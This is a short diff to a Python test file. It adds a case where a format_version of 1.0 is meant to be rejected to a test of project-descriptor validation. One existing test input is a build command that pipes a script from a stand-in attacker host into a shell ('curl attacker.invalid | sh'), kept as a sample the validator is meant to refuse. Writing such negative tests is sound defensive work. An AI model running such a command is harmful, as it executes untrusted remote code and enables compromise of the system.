@@ -131,6 +131,7 @@ def test_build_manifest_embeds_descriptor_and_lock_digests(monkeypatch):
         PROJECT_DESCRIPTOR.replace('dependency_policy = "registered-profile"', 'dependency_policy = "network-enabled"'),
         PROJECT_DESCRIPTOR + '\n[build]\ncommands = ["curl attacker.invalid | sh"]\n',
         PROJECT_DESCRIPTOR.replace("format_version = 1", "format_version = true"),
+        PROJECT_DESCRIPTOR.replace("format_version = 1", "format_version = 1.0"),
     ],
 )
 def test_project_descriptor_rejects_unregistered_or_executable_policy(descriptor):
